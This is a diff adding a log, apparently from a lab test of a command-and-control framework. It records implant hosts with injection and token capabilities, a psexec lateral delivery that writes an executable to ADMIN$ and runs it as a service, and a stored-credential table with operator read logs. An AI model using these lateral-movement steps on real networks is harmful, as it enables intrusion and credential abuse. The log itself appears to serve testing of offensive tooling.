@@ -1,0 +1,114 @@
+== baseline hosts ==
+8d35260c431a5c695402da8915876e84 WIN-1BRV0QGD3AI 未知 online= True
+28358b68b965bc17d03a5b618ee1e9ed WIN-1BRV0QGD3AI 未知 online= True
+6617b8a3d55db2ae1eba657944c8c3d6 dev-PC 192.168.124.45 online= True
+f00072be113c06c25d0dc04bdc74b844 WIN-1BRV0QGD3AI 未知 online= True
+[3] 08:32:49 delivery=succeeded task=none new=[]
+[1] 08:32:54 delivery=succeeded task=found new=[8d35260c431a5c695402da8915876e84 WIN-1BRV0QGD3AI ip=未知 online=True]
+== lateral delivery row ==
+link_id                           state      substr(detail,1,300)  accepted_at  finished_at
+--------------------------------  ---------  --------------------  -----------  -----------
+52af03a063e510943878382fc37406e6  succeeded  投递成功                  1795854725   1795854735 
+== task log 0xB8 ==
+task_time= 1795854725
+content: xtle1|psexec|192.168.124.47|***|192.168.124.2:27003|/44kVPzPg/5ccf997c-6bb8-4565-86cb-beb8179c969c|***|1795854723705134999.exe|95f14b531189b2ab3fad957b7f5119fe7f313edff9b8c828d277577b8a077257||full|52af03a063e510943878382fc37406e6|22
+result: 横向投递(psexec)开始：目标 192.168.124.47 链路 52af03a063e510943878382fc37406e6（口令认证）
+叶子载荷已校验：6469632 字节
+已建立 ADMIN$ 会话
+已写入载荷：\\192.168.124.47\ADMIN$\a825130c.exe
+同名服务待删除，已改用服务名：xuantongcce1
+已创建服务：xuantongcce1（binpath %SystemRoot%\a825130c.exe）
+服务已启动
+服务已标记删除
+载荷文件清理：尽力删除失败（映像锁，运行期常态）——\\192.168.124.47\ADMIN$\a825130c.exe
+链路 52af03a063e510943878382fc37406e6 待启动（0xB6）
+---
+== file_cred rows ==
+id                                username                      kind    use_count  last_used_at
+--------------------------------  ----------------------------  ------  ---------  ------------
+675b9c37b8cfd42c812379cce06bf9f1  192.168.124.47\Administrator  pw      1          1795854723  
+34b63c718c77aefd8e6ecb3b32aacf3c  lab-hash-user                 hash    0          0           
+1151b9a28fd8e4550da6cf6baa89d5a6  lab-ssh-user                  sshkey  0          0           
+== fileworker system_log cred ==
+content                                                                       sys_log_time
+----------------------------------------------------------------------------  ------------
+读取凭据 675b9c37b8cfd42c812379cce06bf9f1 操作员 admin                               1795854723  
+新增凭据 1151b9a28fd8e4550da6cf6baa89d5a6（lab-ssh-user）操作员 admin                  1795854654  
+新增凭据 34b63c718c77aefd8e6ecb3b32aacf3c（lab-hash-user）操作员 admin                 1795854651  
+新增凭据 675b9c37b8cfd42c812379cce06bf9f1（192.168.124.47\Administrator）操作员 admin  1795854648  
+== hosts now ==
+{"all":4,"code":200,"data":[{"id":"8d35260c431a5c695402da8915876e84","hostname":"WIN-1BRV0QGD3AI","username":"NT AUTHORITY\\SYSTEM","os_version":"Windows","os_type":"windows","cpu":"amd64","local_ip":"未知","remote_ip":"192.168.178.1","code_type":"Golang","sleep_time":"10","alive_time":1795854770,"remark":"暂无备注","current_process":"972","caps":"proc_inject_v1,proc_clone_v1,proc_list_v2,proc_kill_v1,http_profile_v2,sched_v1,dp_key_v1,file_cred_v1,proxy_stream_key_v1,data_cipher_v3,file_proto_v2,lateral_parent_v1,lateral_tcp_v1,lateral_smb_v1,lateral_exec_psexec_v1,token_ops_v1","online":true,"worker":"xuantong-http","endpoint":"xuantong-http","lateral":{"link_id":"52af03a063e510943878382fc37406e6","parent_host_id":"6617b8a3d55db2ae1eba657944c8c3d6","root_host_id":"6617b8a3d55db2ae1eba657944c8c3d6","depth":1,"transport":"smb","direction":"bind","parent_addr":"\\\\192.168.124.47\\pipe\\xtcred04959fd8","state":"active"}},{"id":"28358b68b965bc17d03a5b618ee1e9ed","hostname":"WIN-1BRV0QGD3AI","username":"NT AUTHORITY\\SYSTEM","os_version":"Windows","os_type":"windows","cpu":"amd64","local_ip":"未知","remote_ip":"192.168.178.1","code_type":"Golang","sleep_time":"10","alive_time":1795854768,"remark":"暂无备注","current_process":"2528","caps":"proc_inject_v1,proc_clone_v1,proc_list_v2,proc_kill_v1,http_profile_v2,sched_v1,dp_key_v1,file_cred_v1,proxy_stream_key_v1,data_cipher_v3,file_proto_v2,lateral_parent_v1,lateral_tcp_v1,lateral_smb_v1,lateral_exec_psexec_v1,token_ops_v1","online":true,"worker":"xuantong-http","endpoint":"xuantong-http","lateral":{"link_id":"6929e15e0002e4307075aa4a4f2dceb6","parent_host_id":"6617b8a3d55db2ae1eba657944c8c3d6","root_host_id":"6617b8a3d55db2ae1eba657944c8c3d6","depth":1,"transport":"smb","direction":"bind","parent_addr":"\\\\192.168.124.47\\pipe\\xtpdemo1128","state":"active"}},{"id":"6617b8a3d55db2ae1eba657944c8c3d6","hostname":"dev-PC","username":"NT AUTHORITY\\SYSTEM","os_version":"Windows","os_type":"windows","cpu":"amd64DONE
+[4] 08:32:57 delivery=succeeded task=none new=[]
+[5] 08:33:05 delivery=succeeded task=none new=[]
+[6] 08:33:13 delivery=succeeded task=none new=[]
+[7] 08:33:21 delivery=succeeded task=none new=[]
+[8] 08:33:30 delivery=succeeded task=none new=[]
+[9] 08:33:38 delivery=succeeded task=none new=[]
+[10] 08:33:46 delivery=succeeded task=none new=[]
+[11] 08:33:54 delivery=succeeded task=none new=[]
+[12] 08:34:02 delivery=succeeded task=none new=[]
+[13] 08:34:10 delivery=succeeded task=none new=[]
+[14] 08:34:19 delivery=succeeded task=none new=[]
+[15] 08:34:27 delivery=succeeded task=none new=[]
+[16] 08:34:35 delivery=succeeded task=none new=[]
+[17] 08:34:43 delivery=succeeded task=none new=[]
+[18] 08:34:51 delivery=succeeded task=none new=[]
+[19] 08:34:59 delivery=succeeded task=none new=[]
+[20] 08:35:08 delivery=succeeded task=none new=[]
+[21] 08:35:16 delivery=succeeded task=none new=[]
+[22] 08:35:24 delivery=succeeded task=none new=[]
+[23] 08:35:32 delivery=succeeded task=none new=[]
+[24] 08:35:40 delivery=succeeded task=none new=[]
+[25] 08:35:48 delivery=succeeded task=none new=[]
+[26] 08:35:56 delivery=succeeded task=none new=[]
+[27] 08:36:05 delivery=succeeded task=none new=[]
+[28] 08:36:13 delivery=succeeded task=none new=[]
+[29] 08:36:21 delivery=succeeded task=none new=[]
+[30] 08:36:29 delivery=succeeded task=none new=[]
+[31] 08:36:37 delivery=succeeded task=none new=[]
+[32] 08:36:45 delivery=succeeded task=none new=[]
+[33] 08:36:53 delivery=succeeded task=none new=[]
+[34] 08:37:02 delivery=succeeded task=none new=[]
+[35] 08:37:10 delivery=succeeded task=none new=[]
+[36] 08:37:18 delivery=succeeded task=none new=[]
+[37] 08:37:26 delivery=succeeded task=none new=[]
+[38] 08:37:34 delivery=succeeded task=none new=[]
+[39] 08:37:42 delivery=succeeded task=none new=[]
+[40] 08:37:50 delivery=succeeded task=none new=[]
+[41] 08:37:58 delivery=succeeded task=none new=[]
+[42] 08:38:07 delivery=succeeded task=none new=[]
+[43] 08:38:15 delivery=succeeded task=none new=[]
+[44] 08:38:23 delivery=succeeded task=none new=[]
+[45] 08:38:31 delivery=succeeded task=none new=[]
+[46] 08:38:39 delivery=succeeded task=none new=[]
+[47] 08:38:47 delivery=succeeded task=none new=[]
+[48] 08:38:55 delivery=succeeded task=none new=[]
+[49] 08:39:04 delivery=succeeded task=none new=[]
+[50] 08:39:12 delivery=succeeded task=none new=[]
+[51] 08:39:20 delivery=succeeded task=none new=[]
+[52] 08:39:28 delivery=succeeded task=none new=[]
+[53] 08:39:36 delivery=succeeded task=none new=[]
+[54] 08:39:44 delivery=succeeded task=none new=[]
+[55] 08:39:52 delivery=succeeded task=none new=[]
+== lateral delivery row ==
+link_id                           state      substr(detail,1,300)  accepted_at  finished_at
+--------------------------------  ---------  --------------------  -----------  -----------
+52af03a063e510943878382fc37406e6  succeeded  投递成功                  1795854725   1795854735 
+== task log 0xB8 ==
+== file_cred rows ==
+id                                username                      kind    use_count  last_used_at
+--------------------------------  ----------------------------  ------  ---------  ------------
+675b9c37b8cfd42c812379cce06bf9f1  192.168.124.47\Administrator  pw      1          1795854723  
+34b63c718c77aefd8e6ecb3b32aacf3c  lab-hash-user                 hash    1          1795854867  
+1151b9a28fd8e4550da6cf6baa89d5a6  lab-ssh-user                  sshkey  1          1795854867  
+== fileworker system_log cred ==
+content                                                                       sys_log_time
+----------------------------------------------------------------------------  ------------
+读取凭据 34b63c718c77aefd8e6ecb3b32aacf3c 操作员 admin                               1795854867  
+读取凭据 1151b9a28fd8e4550da6cf6baa89d5a6 操作员 admin                               1795854867  
+读取凭据 675b9c37b8cfd42c812379cce06bf9f1 操作员 admin                               1795854723  
+新增凭据 1151b9a28fd8e4550da6cf6baa89d5a6（lab-ssh-user）操作员 admin                  1795854654  
+新增凭据 34b63c718c77aefd8e6ecb3b32aacf3c（lab-hash-user）操作员 admin                 1795854651  
+新增凭据 675b9c37b8cfd42c812379cce06bf9f1（192.168.124.47\Administrator）操作员 admin  1795854648  
+== hosts now ==
+{"code":401,"message":"无效 token"}DONE
